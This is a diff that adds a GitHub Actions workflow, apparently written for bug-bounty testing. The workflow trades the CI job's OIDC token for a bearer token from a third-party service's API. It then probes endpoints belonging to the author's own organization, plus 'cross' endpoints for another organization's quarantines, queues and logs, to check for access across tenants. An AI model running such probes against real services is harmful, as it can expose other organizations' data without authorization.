@@ -1,0 +1,30 @@
+name: h1 oidc probe
+on: [push, workflow_dispatch]
+permissions:
+  id-token: write
+  contents: read
+jobs:
+  probe:
+    runs-on: ubuntu-latest
+    steps:
+      - name: exchange and probe
+        run: |
+          set -u
+          IDT=$(curl -sS -H "Authorization: bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN" "$ACTIONS_ID_TOKEN_REQUEST_URL&audience=https%3A%2F%2Fapi.mergify.com" | python3 -c 'import sys,json;print(json.load(sys.stdin)["value"])')
+          RESP=$(curl -sS -X POST https://api.mergify.com/v1/ci/oidc/exchange -H 'content-type: application/json' -d "{\"id_token\":\"$IDT\"}")
+          TOK=$(printf '%s' "$RESP" | python3 -c 'import sys,json;d=json.load(sys.stdin);print(d.get("token",""))')
+          if [ -z "$TOK" ]; then echo "EXCHANGE FAILED: $RESP"; exit 0; fi
+          echo "exchange ok, token length ${#TOK}"
+          probe() { printf '%s -> ' "$1"; code=$(curl -sS -o /tmp/b -w '%{http_code}' -H "Authorization: Bearer $TOK" "$2"); printf '%s ' "$code"; head -c 200 /tmp/b; echo; }
+          probe own-quarantines   https://api.mergify.com/v1/ci/daronmaal22021991-max/repositories/h1-daronmal666-mergify-test/quarantines
+          probe own-test-states   https://api.mergify.com/v1/ci/daronmaal22021991-max/repositories/h1-daronmal666-mergify-test/test-states
+          probe cross-quarantines https://api.mergify.com/v1/ci/Mergifyio/repositories/mergify-cli/quarantines
+          probe cross-teststates  https://api.mergify.com/v1/ci/Mergifyio/repositories/mergify-cli/test-states
+          probe own-queues        https://api.mergify.com/v1/repos/daronmaal22021991-max/h1-daronmal666-mergify-test/queues
+          probe cross-queues      https://api.mergify.com/v1/repos/Mergifyio/mergify-cli/queues
+          probe own-org-logs      https://api.mergify.com/v1/orgs/daronmaal22021991-max/logs
+          probe cross-org-logs    https://api.mergify.com/v1/orgs/Mergifyio/logs
+          probe application       https://api.mergify.com/v1/application
+          probe own-trustpolicies https://api.mergify.com/v1/ci/daronmaal22021991-max/oidc/trust-policies
+          probe own-mq-settings   https://api.mergify.com/v1/orgs/daronmaal22021991-max/merge-queue/settings
+          probe user              https://api.mergify.com/v1/user
